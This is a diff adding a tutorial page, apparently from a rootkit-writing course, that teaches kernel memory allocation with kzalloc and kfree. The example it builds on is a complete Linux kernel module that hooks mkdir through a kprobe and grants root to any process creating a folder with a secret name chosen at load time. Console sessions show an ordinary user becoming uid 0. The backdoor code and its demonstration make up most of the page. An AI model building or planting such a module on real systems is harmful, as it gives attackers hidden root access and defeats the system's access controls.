@@ -1,0 +1,179 @@
+---
+title: Asking for memory
+description: Store a name chosen at load time in memory the kernel gives the module, and give it back.
+---
+
+import Call from '../../../../components/Call.astro';
+import Next from '../../../../components/Next.astro';
+import StateMemory from '../../../../components/diagrams/StateMemory.astro';
+
+A rootkit works with names it only learns once it's running: the folder that triggers it, or a file to hide. A name can be any length, so the module can't keep it in a variable of a fixed size. It asks the kernel for exactly enough memory instead, while it runs. This is called *allocating* memory.
+
+An ordinary C program calls `malloc` for this. A module can't, because `malloc` belongs to the C library, and there is no C library in the kernel. The kernel has its own functions:
+
+|                  | In a program | In the kernel                                |
+| ---------------- | ------------ | -------------------------------------------- |
+| Allocate memory  | `malloc`     | `kzalloc`, which also fills it with zeros    |
+| Free it          | `free`       | `kfree`                                      |
+
+Both `malloc` and `kzalloc` return the address of the memory that they allocated:
+
+<StateMemory />
+
+## A name chosen at load time
+
+Until now the trigger `rklings.e` was written into the handler, so it could never change. We'll make it a setting, like `active`, and let whoever loads the module choose it. The handler then watches for whatever name it was given.
+
+The name's length isn't known until the module loads, so a fixed variable won't do. The module asks for a piece of memory the size of the name and copies the name into it. It keeps this copy in memory it controls, and [A file for the state](/foundations/state-and-ownership/state-file/) will later move that memory into one place the module looks after.
+
+Change `rklings.c`. The marked lines are the change; everything from `module_init` to the end stays as it is:
+
+```c title="rklings.c" ins={6,12-13,15,24,36,38-41,43-47,49-50,56-57,64}
+#include <linux/module.h>
+#include <linux/kprobes.h>
+#include <linux/sched.h>
+#include <linux/uaccess.h>
+#include <asm/ptrace.h>
+#include <linux/slab.h>
+#include "creds.h"
+
+static bool active = true;
+module_param(active, bool, 0);
+
+static char *trigger = "rklings.e";
+module_param(trigger, charp, 0);
+
+static char *secret;
+
+static int on_mkdir(struct kprobe *probe, struct pt_regs *regs)
+{
+	struct pt_regs *args = (struct pt_regs *)regs_get_kernel_argument(regs, 0);
+	char name[128];
+
+	if (strncpy_from_user(name, (const char __user *)args->di, sizeof(name)) <= 0)
+		return 0;
+	if (active && strcmp(name, secret) == 0)
+		rk_escalate_pid(task_ppid_nr(current));
+	return 0;
+}
+
+static struct kprobe probe = {
+	.symbol_name = "__x64_sys_mkdir",
+	.pre_handler = on_mkdir,
+};
+
+static int rk_init(void)
+{
+	int error;
+
+	secret = kzalloc(strlen(trigger) + 1, GFP_KERNEL);
+	if (!secret)
+		return -ENOMEM;
+	memcpy(secret, trigger, strlen(trigger) + 1);
+
+	error = register_kprobe(&probe);
+	if (error) {
+		kfree(secret);
+		return error;
+	}
+
+	pr_info("rklings: loaded, watching for %s\n", secret);
+	return 0;
+}
+
+static void rk_exit(void)
+{
+	unregister_kprobe(&probe);
+	pr_info("rklings: unloaded\n");
+	kfree(secret);
+}
+
+module_init(rk_init);
+module_exit(rk_exit);
+
+MODULE_LICENSE("GPL");
+MODULE_DESCRIPTION("Gives root on a folder name chosen at load time");
+```
+
+The name's length is `strlen(trigger) + 1`, one byte for each letter and one for the zero that ends the string. This is the call that asks for that many bytes:
+
+<Call
+	name="kzalloc"
+	does="Allocates memory in the kernel, and fills it with zeros."
+	header="linux/slab.h"
+	code={'secret = kzalloc(`strlen(trigger) + 1`, `GFP_KERNEL`);'}
+	args={[
+		{ name: 'size in bytes', text: 'Room for the name, and the zero byte that ends it.' },
+		{ name: 'allocation flags', text: 'How the kernel may find the memory. `GFP_KERNEL` is an ordinary request, for which it may wait until memory is free.' },
+	]}
+	returns="The address of the memory, or `NULL` if the allocation failed."
+	undo="kfree(secret)"
+	source={{
+		snippet: 'kzalloc',
+		note: '`kzalloc` leads to this function. It does the same as `kmalloc`, and adds a flag that asks for zeros.',
+		mark: ['__GFP_ZERO'],
+	}}
+/>
+
+Using a pointer that is `NULL` would crash the kernel, as in [Reading a crash report](/foundations/first-kernel-module/reading-a-crash-report/). So we check for it and return `-ENOMEM`, the error from the last chapter, and the kernel doesn't keep the module.
+
+## The hook and the state
+
+The handler reads `secret`, and a program can create a folder at any moment. The name must be ready before the first call of the handler, and it must stay until after the last one:
+
+- `rk_init` fills `secret` first, and registers the probe after that. If registering fails, it frees `secret`, because the kernel doesn't call `rk_exit` for a module that failed to load.
+- `rk_exit` takes the probe out first. `unregister_kprobe` also waits for a handler that is still running, so nothing reads `secret` anymore when we free it.
+
+If the probe were registered first, the handler could read `secret` while it's still `NULL`, and crash the kernel. If `secret` were freed first, the handler could read memory that the kernel has already given to someone else.
+
+## Trying it
+
+Build the module in the virtual machine and load it with the default name. It works as before:
+
+```console
+# cd /root/code/rklings
+# make
+# insmod ./rklings.ko
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=0(root) gid=0(root) groups=0(root)
+alice$ rmdir rklings.e
+alice$ exit
+# rmmod rklings
+```
+
+Now load it with a name of your own. The rootkit watches for that one instead:
+
+```console
+# insmod ./rklings.ko trigger=.cache.lock
+# dmesg | tail -n 1
+[   24.108201] rklings: loaded, watching for .cache.lock
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=1001(alice) gid=1001(alice) groups=1001(alice)
+alice$ mkdir .cache.lock
+alice$ id
+uid=0(root) gid=0(root) groups=0(root)
+alice$ rmdir .cache.lock
+alice$ exit
+# rmmod rklings
+```
+
+The trigger is no longer in the module's code. `rklings.e` now does nothing, and `.cache.lock`, a name the module only saw at load time and kept in memory it asked for, is the one that gives root.
+
+## Further reading
+
+- The kernel documentation on
+  [memory allocation](https://docs.kernel.org/core-api/memory-allocation.html).
+- Kaiwan N. Billimoria, *Linux Kernel Programming*, 2nd edition, chapter 8, explains `kzalloc` and `kfree`, and
+  the mistakes that are easy to make with them.
+
+<Next question="What happens if we forget kfree?" href="/foundations/state-and-ownership/lost-memory/" page="3.3 Memory that is lost">
+
+Without the last line of `rk_exit`, the module would still give root, so we wouldn't notice that the memory is missing.
+
+</Next>
